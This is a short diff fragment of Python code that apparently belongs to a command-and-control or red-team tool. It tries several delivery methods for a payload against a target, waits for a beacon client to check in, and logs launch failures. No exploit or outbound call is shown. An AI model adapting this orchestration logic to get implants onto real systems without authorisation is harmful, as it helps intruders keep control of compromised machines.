+            tlog(f"[handoff] {name} delivery did not launch")
+            continue
+        client_id = _wait_for_beacon_client(target, sessions_dir, payload, wait_s, tlog)
+        if client_id:
+            return client_id
+        tlog(f"[handoff] {name} launched but no beacon check-in within {wait_s:.0f}s")
+    return ""
 
 
 def _mark_status(target: str, sessions_dir: Path, status: str, client_id: str = "") -> None:
